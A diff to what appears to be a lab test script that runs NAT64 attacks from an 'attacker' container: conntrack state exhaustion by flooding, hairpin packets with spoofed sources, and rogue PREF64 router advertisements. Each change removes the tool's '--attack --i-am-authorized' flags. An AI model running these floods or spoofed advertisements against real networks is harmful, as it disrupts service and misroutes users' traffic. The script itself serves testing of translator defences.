@@ -82,7 +82,7 @@ echo "== nat64-pool-exhaust (flood distinct translated flows -> shared NAT44 sta
 onsh nat64 "conntrack -F 2>/dev/null"
 BEFORE=$(ct_v4)
 echo "  NAT44 (ipv4) conntrack entries BEFORE: ${BEFORE}"
-on attacker $PT nat64 pool-exhaust -i eth1 --attack --i-am-authorized \
+on attacker $PT nat64 pool-exhaust -i eth1 \
    --target "$PREF64" --prefix "$PREF64" --v4-dst "$SERVER_V4" \
    --proto tcp-syn --dport 80 --num 1000 \
    --gateway "$NAT64_V6" --router-mac "$NAT64_MAC" -c 1 >/tmp/exhaust.log 2>&1
@@ -100,7 +100,7 @@ else no "NAT44 state did not climb as expected (${BEFORE}->${AFTER})"; fi
 echo "  -- demonstrate 'fresh flow refused' with an ARTIFICIAL state cap (stand-in; see note) --"
 CAP=50
 onsh nat64 "iptables -I FORWARD -m connlimit --connlimit-above ${CAP} --connlimit-mask 0 -j DROP; conntrack -F 2>/dev/null"
-on attacker $PT nat64 pool-exhaust -i eth1 --attack --i-am-authorized \
+on attacker $PT nat64 pool-exhaust -i eth1 \
    --target "$PREF64" --prefix "$PREF64" --v4-dst "$SERVER_V4" \
    --proto tcp-syn --dport 80 --num 400 \
    --gateway "$NAT64_V6" --router-mac "$NAT64_MAC" -c 1 >/dev/null 2>&1
@@ -128,7 +128,7 @@ onsh nat64 "conntrack -F 2>/dev/null"
 cap_start nat64   nat64 "udp and port 53"     /tmp/hp-tun.cap 6
 cap_start server4 eth1  "udp and port 53"     /tmp/hp-srv.cap 6
 sleep 1
-on attacker $PT nat64 hairpin -i eth1 --attack --i-am-authorized \
+on attacker $PT nat64 hairpin -i eth1 \
    --target "$PREF64" --prefix "$PREF64" --v4-src 100.64.0.9 --v4-dst "$SERVER_V4" \
    --gateway "$NAT64_V6" --router-mac "$NAT64_MAC" -c 1 >/tmp/hairpin.log 2>&1
 sleep 2
@@ -145,7 +145,7 @@ else no "no forwarding observed (translator appears to drop source-in-Pref64)"; 
 # not a general source-in-Pref64 filter. So tayga's only hairpin-ish guard is incidental.
 cap_start server4 eth1 "udp and port 53" /tmp/hp-ng.cap 5
 sleep 1
-on attacker $PT nat64 hairpin -i eth1 --attack --i-am-authorized \
+on attacker $PT nat64 hairpin -i eth1 \
    --target "$PREF64" --prefix "$PREF64" --v4-src 203.0.113.10 --v4-dst "$SERVER_V4" \
    --gateway "$NAT64_V6" --router-mac "$NAT64_MAC" -c 1 >/dev/null 2>&1
 sleep 1.5
@@ -166,7 +166,7 @@ onsh client6 "rm -f /tmp/ra.pcapf"
 # the capture is still open, and a default (buffered) -w file would read back empty.
 onbg client6 sh -c "timeout 9 tcpdump -U -w /tmp/ra.pcapf -i eth1 'icmp6 and ip6[40]==134' >/dev/null 2>&1"
 sleep 1.5
-on attacker $PT nat64 pref64-rogue -i eth1 --attack --i-am-authorized \
+on attacker $PT nat64 pref64-rogue -i eth1 \
    --target "$ROGUE_PREFIX" --prefix "$ROGUE_PREFIX" --lifetime 1800 -c 3 --rate 2 >/tmp/pref64.log 2>&1
 sleep 3
 echo "  RAs with a PREF64 option captured at client6 (parsed by scapy):"
